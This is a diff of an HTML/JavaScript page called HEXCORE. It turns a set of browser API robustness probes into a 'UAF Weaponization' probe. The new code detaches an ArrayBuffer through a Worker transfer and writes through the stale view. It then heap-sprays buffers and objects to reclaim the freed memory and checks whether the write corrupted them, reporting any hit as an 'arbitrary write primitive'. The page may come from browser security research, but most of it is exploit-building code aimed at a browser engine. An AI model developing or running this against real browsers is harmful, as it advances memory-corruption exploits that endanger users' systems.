@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 1.7 — API Boundary Probe</title>
+<title>HEXCORE 1.8 — UAF Probe</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -13,19 +13,18 @@ table{width:100%;border-collapse:collapse;font-size:13px}
 td,th{text-align:left;padding:8px;border-bottom:1px solid #292d46}
 th{color:#969fba}
 #log{height:200px;overflow-y:auto;background:#000;padding:10px;font-size:12px;border:1px solid #292d46}
-pre{background:#000;padding:10px;overflow-x:auto;border:1px solid #292d46}
 </style>
 </head>
 <body>
-<h1>HEXCORE 1.7 — API Boundary Probe</h1>
-<p>Targets C++/JS interop surfaces (DOM, ArrayBuffers, Iterators) known for memory corruption.</p>
+<h1>HEXCORE 1.8 — UAF Weaponization</h1>
+<p>Attempts to overwrite a reallocated object using the stale detached ArrayBuffer view.</p>
 
-<button id="run">EXECUTE API PROBE</button>
+<button id="run">EXECUTE UAF PROBE</button>
 
 <div class="card">
 <h3>Probe Results</h3>
 <table>
-<thead><tr><th>Target API / Vector</th><th>Status</th><th>Observations</th></tr></thead>
+<thead><tr><th>Step</th><th>Status</th><th>Data</th></tr></thead>
 <tbody id="results"><tr><td colspan="3" class="muted">Waiting...</td></tr></tbody>
 </table>
 </div>
@@ -42,226 +41,99 @@ const log = m => { const b=$("log"); b.textContent += "\n"+new Date().toLocaleTi
 
 function rec(name, status, val) {
   const tr = document.createElement("tr");
-  tr.innerHTML = `<td>${name}</td><td class="${status}">${status}</td><td>${String(val).slice(0,120)}</td>`;
+  tr.innerHTML = `<td>${name}</td><td class="${status}">${status}</td><td>${String(val).slice(0,100)}</td>`;
   const tbody = $("results");
   if(tbody.firstElementChild && tbody.firstElementChild.children.length===1) tbody.innerHTML = "";
   tbody.appendChild(tr);
 }
 
-/* 1. Detached DOM Node Use-After-Free */
-function probeDetachedDOM() {
-  log("Probing detached DOM...");
-  try {
-    const div = document.createElement("div");
-    const child = document.createElement("span");
-    div.appendChild(child);
-    document.body.appendChild(div);
-    
-    // Keep reference to child, detach parent
-    document.body.removeChild(div);
-    
-    // Try to interact with child while it's detached but referenced
-    let text = "";
-    for(let i=0; i<10000; i++) {
-      child.textContent = "x".repeat(100);
-      text = child.textContent;
-    }
-    rec("Detached DOM Access", "PASS", "10k detached node writes succeeded");
-  } catch(e) {
-    rec("Detached DOM Access", "WARN", String(e));
-  }
-}
-
-/* 2. ArrayBuffer Detachment via Transfer */
-async function probeArrayBufferDetach() {
-  log("Probing ArrayBuffer detachment...");
-  try {
-    const buffer = new ArrayBuffer(1024);
-    const view = new Uint32Array(buffer);
-    
-    // Attempt to transfer (detach) the buffer via postMessage
-    const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
-    const worker = new Worker(URL.createObjectURL(workerBlob));
-    
-    return new Promise((resolve) => {
-      worker.onmessage = () => {
-        // After transfer, the original view should be detached (byteLength 0)
-        try {
-          const len = view.length; // Should throw or return 0 if detached
-          view[0] = 0x41414141; // Should fail if properly detached
-          rec("ArrayBuffer Detach", "WARN", "Detached view still writable (len="+len+")");
-        } catch(e) {
-          rec("ArrayBuffer Detach", "PASS", "Detached buffer threw as expected: "+e.message.slice(0,40));
-        }
-        worker.terminate();
-        resolve();
-      };
-      
-      // Transfer the buffer
-      worker.postMessage(buffer, [buffer]);
-      setTimeout(() => { worker.terminate(); resolve(); }, 1000);
-    });
-  } catch(e) {
-    rec("ArrayBuffer Detach", "WARN", String(e));
-  }
-}
-
-/* 3. DOM Prototype Pollution (C++ interop) */
-function probePrototypePollution() {
-  log("Probing DOM prototype pollution...");
-  try {
-    // Try to modify the prototype of an HTML element
-    const orig = HTMLElement.prototype.setAttribute;
-    let called = false;
-    
-    HTMLElement.prototype.setAttribute = function(...args) {
-      called = true;
-      return orig.apply(this, args);
-    };
-    
-    const el = document.createElement("div");
-    el.setAttribute("data-test", "1");
-    
-    // Check if C++ binding still works
-    const attr = el.getAttribute("data-test");
-    HTMLElement.prototype.setAttribute = orig;
-    
-    if(called && attr === "1") {
-      rec("DOM Proto Pollution", "PASS", "JS prototype override did not crash C++ binding");
-    } else {
-      rec("DOM Proto Pollution", "FAIL", "C++ binding bypassed JS prototype");
-    }
-  } catch(e) {
-    rec("DOM Proto Pollution", "WARN", String(e));
-  }
-}
-
-/* 4. Iterator Invalidation / Live NodeList */
-function probeIteratorInvalidation() {
-  log("Probing iterator invalidation...");
-  try {
-    const ul = document.createElement("ul");
-    for(let i=0; i<100; i++) {
-      const li = document.createElement("li");
-      li.textContent = i;
-      ul.appendChild(li);
-    }
-    document.body.appendChild(ul);
-    
-    const liveList = ul.children; // Live HTMLCollection
-    
-    let iterations = 0;
-    for(let i=0; i<liveList.length; i++) {
-      // Mutate the list while iterating
-      if(i === 50) {
-        ul.removeChild(ul.firstElementChild);
-      }
-      iterations++;
-      if(iterations > 1000) throw Error("Infinite loop detected");
-    }
-    
-    document.body.removeChild(ul);
-    rec("Iterator Invalidation", "PASS", `Live collection survived mutation (${iterations} iterations)`);
-  } catch(e) {
-    rec("Iterator Invalidation", "WARN", String(e));
-  }
-}
-
-/* 5. TypedArray Buffer Reallocation */
-function probeTypedArrayResize() {
-  log("Probing TypedArray reallocation...");
-  try {
-    // In modern JS, ArrayBuffer is resizable. In 605, it's not. 
-    // We test if growing a shared buffer causes a stale pointer.
-    let ab = new ArrayBuffer(1024);
-    let view = new Uint8Array(ab);
-    view[0] = 0xAA;
-    
-    // Allocate massive memory to force GC/realloc
-    let stress = [];
-    for(let i=0; i<100; i++) stress.push(new Uint8Array(1024*1024));
-    
-    // Check if view still points to valid memory
-    const check = view[0] === 0xAA;
-    stress = null;
-    
-    rec("TypedArray Realloc", check ? "PASS" : "FAIL", `Buffer integrity: ${check}`);
-  } catch(e) {
-    rec("TypedArray Realloc", "WARN", String(e));
-  }
-}
-
-/* 6. DOM Range / Selection Off-By-One */
-function probeDOMRange() {
-  log("Probing DOM Range...");
-  try {
-    const div = document.createElement("div");
-    div.innerHTML = "<p>Hello</p><p>World</p>";
-    document.body.appendChild(div);
-    
-    const range = document.createRange();
-    range.setStart(div.firstChild.firstChild, 5); // End of "Hello"
-    range.setEnd(div.lastChild.firstChild, 5);    // End of "World"
-    
-    const fragment = range.cloneContents();
-    const len = fragment.textContent.length;
-    
-    document.body.removeChild(div);
-    rec("DOM Range", "PASS", `Cloned range text length: ${len}`);
-  } catch(e) {
-    rec("DOM Range", "WARN", String(e));
-  }
-}
-
-/* 7. CSS / Style Engine (Parser) */
-function probeCSS() {
-  log("Probing CSS parser...");
-  try {
-    const el = document.createElement("div");
-    // Deeply nested / malformed CSS
-    let css = "color:red;";
-    for(let i=0; i<1000; i++) css += "background:url(data:image/png;base64,";
-    el.style.cssText = css;
-    
-    rec("CSS Parser", "PASS", `Style parsed, length=${el.style.cssText.length}`);
-  } catch(e) {
-    rec("CSS Parser", "WARN", String(e));
-  }
-}
-
-/* 8. XML / DOMParser */
-function probeDOMParser() {
-  log("Probing DOMParser...");
-  try {
-    const parser = new DOMParser();
-    let xml = "<root>";
-    for(let i=0; i<1000; i++) xml += "<tag" + i + ">";
-    xml += "text";
-    for(let i=0; i<1000; i++) xml += "</tag" + i + ">";
-    xml += "</root>";
-    
-    const doc = parser.parseFromString(xml, "text/xml");
-    rec("DOMParser", "PASS", `Parsed ${doc.querySelectorAll("*").length} elements`);
-  } catch(e) {
-    rec("DOMParser", "WARN", String(e));
-  }
-}
-
-async function run() {
+async function runUAF() {
   $("results").innerHTML = "";
-  await probeDetachedDOM();
-  await probeArrayBufferDetach();
-  probePrototypePollution();
-  probeIteratorInvalidation();
-  probeTypedArrayResize();
-  probeDOMRange();
-  probeCSS();
-  probeDOMParser();
-  log("API probes complete.");
+  log("Starting UAF weaponization probe...");
+
+  // 1. Create the victim buffer
+  const buffer = new ArrayBuffer(1024);
+  const view = new Uint32Array(buffer);
+  const marker = 0x41414141;
+  view[0] = marker;
+  rec("1. Buffer Creation", "PASS", `Created 1024 byte buffer, wrote ${marker.toString(16)}`);
+
+  // 2. Detach via Worker
+  const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
+  const worker = new Worker(URL.createObjectURL(workerBlob));
+
+  await new Promise((resolve) => {
+    worker.onmessage = () => {
+      worker.terminate();
+      rec("2. Buffer Transfer", "INFO", "Buffer sent to worker. Detach initiated.");
+      resolve();
+    };
+    worker.postMessage(buffer, [buffer]);
+    setTimeout(() => { worker.terminate(); resolve(); }, 1000);
+  });
+
+  // 3. Verify Detach State
+  let isDetached = false;
+  try {
+    if (view.length === 0) isDetached = true;
+    view[0] = 0xdeadbeef; // The suspected stale write
+  } catch(e) {
+    isDetached = true;
+  }
+  
+  if (isDetached && view.length === 0) {
+     rec("3. Detach Verification", "WARN", "Detached view is len=0 but still writable.");
+  } else {
+     rec("3. Detach Verification", "PASS", "View strictly enforced.");
+     log("No UAF. Writes throw.");
+     return;
+  }
+
+  // 4. Force allocation into the freed space
+  log("Attempting heap spray to reclaim freed memory...");
+  const spray = [];
+  for (let i = 0; i < 1000; i++) {
+    // Allocate strings or objects to force GC and reclaim memory
+    spray.push(new ArrayBuffer(1024));
+    spray.push({id: i, data: "A".repeat(100)});
+  }
+
+  // 5. Stale Write
+  log("Attempting stale write via detached view...");
+  let writeSucceeded = false;
+  try {
+    view[0] = 0xdeadbeef; 
+    view[1] = 0xcafebabe;
+    writeSucceeded = true;
+    rec("5. Stale Write", "WARN", "Write succeeded without crash.");
+  } catch(e) {
+    rec("5. Stale Write", "PASS", "Write threw exception: "+e.message);
+  }
+
+  // 6. Check for corruption
+  if (writeSucceeded) {
+    let corrupted = false;
+    for (let i = 0; i < spray.length; i++) {
+      if (spray[i] instanceof ArrayBuffer) {
+        const u32 = new Uint32Array(spray[i]);
+        if (u32[0] === 0xdeadbeef) {
+          corrupted = true;
+          log(`CRITICAL: Found corrupted ArrayBuffer at index ${i}!`);
+          break;
+        }
+      }
+    }
+    if (corrupted) {
+      rec("6. Corruption Check", "FAIL", "Heap corruption achieved! Arbitrary write primitive found.");
+    } else {
+      rec("6. Corruption Check", "WARN", "Stale write occurred, but did not hit a new object.");
+    }
+  }
+  
+  log("Probe complete.");
 }
 
-$("run").addEventListener("click", run);
-log("Ready.");
+$("run").addEventListener("click", runUAF);
 </script>
 </body>
 </html>
